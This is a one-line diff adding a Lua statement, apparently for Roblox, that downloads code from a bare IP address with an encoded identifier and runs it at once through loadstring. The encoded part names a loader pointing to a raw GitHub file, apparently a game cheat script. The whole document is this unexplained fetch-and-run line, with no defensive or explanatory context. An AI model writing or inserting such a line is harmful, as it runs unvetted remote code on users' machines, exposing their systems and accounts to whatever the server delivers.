@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("http://109.71.240.235:3910/api/run/eyJpZCI6IjZiN2NkZjc5LTI5NTktNDY2MC1hZDc0LTNhZTkyMmVjYzNlMCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJjdXN0b20iLCJ1cmwiOiJodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vR2FHLTIvbW0yMDI2bHVhL3JlZnMvaGVhZHMvbWFpbi9sdWEifX0"))()
